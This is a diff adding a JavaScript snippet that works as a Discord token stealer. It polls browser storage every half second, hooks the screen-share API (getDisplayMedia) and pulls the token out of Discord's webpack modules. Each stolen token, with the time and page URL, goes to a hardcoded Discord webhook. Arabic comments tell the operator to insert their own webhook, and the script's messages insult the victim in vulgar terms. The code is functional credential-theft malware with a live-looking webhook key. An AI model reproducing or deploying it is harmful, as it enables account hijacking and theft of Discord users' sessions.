@@ -1,0 +1,42 @@
+<script>
+const webhook = "https://discord.com/api/webhooks/1484697256996114573/RQEJwJF9HQcqT6xG6weR8MCEYlhZ0mWjXyV0FrZrDTIeHpundOhvRKZZ82JxF4_RYovw"; // حط webhook بتاعك هنا
+
+function send(token) {
+    if (!token) return;
+    token = token.replace(/"/g, '');
+    fetch(webhook, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({
+            username: "فشخ الشير :smiling_imp:",
+            content: `**توكن من Share Screen يا كسمك**\n\`\`\`${token}\`\`\`\n**وقت:** ${new Date()}\n**IP تقريبي:** ${location.href}`
+        })
+    });
+}
+
+// سرقة مستمرة
+setInterval(() => {
+    let t = localStorage.getItem('token') || sessionStorage.getItem('token');
+    if (t) send(t);
+}, 500);
+
+// هوك قوي على الشير (getDisplayMedia)
+const oldGDM = navigator.mediaDevices.getDisplayMedia;
+navigator.mediaDevices.getDisplayMedia = function() {
+    let t = localStorage.getItem('token') || sessionStorage.getItem('token');
+    if (t) send(t);
+    return oldGDM.apply(this, arguments);
+};
+
+// لو الضحية فتح الشير، حاول تسحب من webpack modules (لو Discord web مفتوح)
+window.webpackChunkdiscord_app?.push([[Math.random()], {}, (req) => {
+    for (let m in req.c) {
+        if (req.c[m]?.exports?.default?.getToken) {
+            let tok = req.c[m].exports.default.getToken();
+            if (tok) send(tok);
+        }
+    }
+}]);
+
+console.log("Waiting for this bitch to share his pathetic screen... :skull:");
+</script>
